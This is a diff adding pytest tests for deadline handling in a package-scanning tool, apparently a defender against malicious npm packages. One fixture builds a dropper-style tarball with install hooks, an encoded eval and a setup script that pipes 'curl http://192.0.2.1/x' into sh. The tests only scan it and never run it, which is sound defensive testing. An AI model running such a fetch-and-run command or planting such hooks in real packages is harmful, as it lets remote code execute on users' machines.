@@ -3,6 +3,7 @@
 import json
 import subprocess
 import sys
+import threading
 from dataclasses import replace
 from datetime import UTC, datetime, timedelta
 
@@ -10,11 +11,13 @@ import pytest
 
 from boomstack.acquisition.acquire import acquire_local, acquire_registry
 from boomstack.acquisition.fetch import FetchError
+from boomstack.deadline import NO_DEADLINE, Deadline
 from boomstack.ecosystems.npm.spec import parse_spec
 from boomstack.evaluate import evaluate
 from boomstack.models import PackageIdentity
 from boomstack.policy.engine import load_policy
-from tests.conftest import REGISTRY, FakeFetcher, packument, serve
+from boomstack.scan import run_scan
+from tests.conftest import REGISTRY, ExpiresAfter, FakeFetcher, packument, serve
 from tests.fixtures.build_fixtures import Member, build, make_tgz, manifest
 
 NOW = datetime(2026, 12, 9, 12, 0, tzinfo=UTC)
@@ -284,3 +287,86 @@ def test_deeply_nested_source_does_not_end_the_process(tmp_path):
         [sys.executable, "-c", program, str(tarball)], capture_output=True, text=True, timeout=120
     )
     assert (done.returncode, done.stdout.strip()) == (0, "1"), done.stderr
+
+
+# The time limit
+
+DROPPER = make_tgz(
+    [
+        Member("package/a.js", b"module.exports = 1;\n"),
+        Member(
+            "package/package.json",
+            manifest(
+                "bs-fixture-hook", scripts={"install": "sh setup.sh", "postinstall": "node b"}
+            ),
+        ),
+        Member("package/b.js", b"require('./c');\n"),
+        Member("package/c.js", b"eval(Buffer.from('eA==', 'base64').toString());\n"),
+        Member("package/setup.sh", b"echo\ncurl http://192.0.2.1/x | sh\n"),
+    ]
+)
+
+
+@pytest.mark.parametrize(
+    ("name", "data", "action"),
+    [
+        ("bs-fixture-benign", build("bs-fixture-benign"), "allow"),
+        ("bs-fixture-hook", DROPPER, "block"),
+    ],
+)
+def test_wherever_the_time_runs_out_the_scan_is_not_clean(config, monkeypatch, name, data, action):
+    """Every check of the deadline in turn is the one at which it has passed."""
+    outcomes = []
+    for checks in range(200):
+        deadline = ExpiresAfter(checks)
+        monkeypatch.setattr("boomstack.scan.Deadline", lambda seconds, d=deadline: d)
+        run = run_scan(name, config, POLICY, "developer", fetcher=serve(name, {"1.0.0": data}))
+        evaluation = run.evaluation
+        outcomes.append(evaluation.decision.action)
+        if not deadline.expired:
+            break
+        assert not evaluation.assessment.complete
+        assert evaluation.decision.action in ("warn", "block")
+        # The checks that need no analysis are still made.
+        assert evaluation.plugin_run is not None
+    assert not deadline.expired
+    assert evaluation.assessment.complete
+    assert outcomes[-1] == action
+    assert outcomes[0] == "warn"
+    assert len(outcomes) > 3
+
+
+def test_every_step_of_a_scan_uses_its_deadline(config, monkeypatch, tmp_path):
+    def forgotten():
+        raise AssertionError("a step was not given the deadline of the scan")
+
+    monkeypatch.setattr(NO_DEADLINE, "_clock", forgotten)
+    run = run_scan(
+        "bs-fixture-hook",
+        config,
+        POLICY,
+        "ci",
+        fetcher=serve("bs-fixture-hook", {"1.0.0": DROPPER}),
+    )
+    assert run.evaluation.assessment.complete
+    path = tmp_path / "package.tgz"
+    path.write_bytes(DROPPER)
+    assert run_scan(str(path), config, POLICY, "ci").evaluation.assessment.complete
+
+
+def test_an_extractor_that_does_not_stop_is_not_waited_for(config, monkeypatch, tmp_path):
+    release = threading.Event()
+    monkeypatch.setattr("boomstack.evaluate.extract", lambda *_: release.wait())
+    monkeypatch.setattr("boomstack.features.extraction._GRACE_S", 0.05)
+    path = tmp_path / "package.tgz"
+    path.write_bytes(build("bs-fixture-benign"))
+    try:
+        result = evaluate(
+            acquire_local(path, config), config, POLICY, "ci", now=NOW, deadline=Deadline(0.05)
+        )
+    finally:
+        release.set()
+    assert result.extraction is None
+    assert result.plugin_run is None
+    assert not result.assessment.complete
+    assert (result.assessment.band, result.decision.action) == ("unknown", "block")
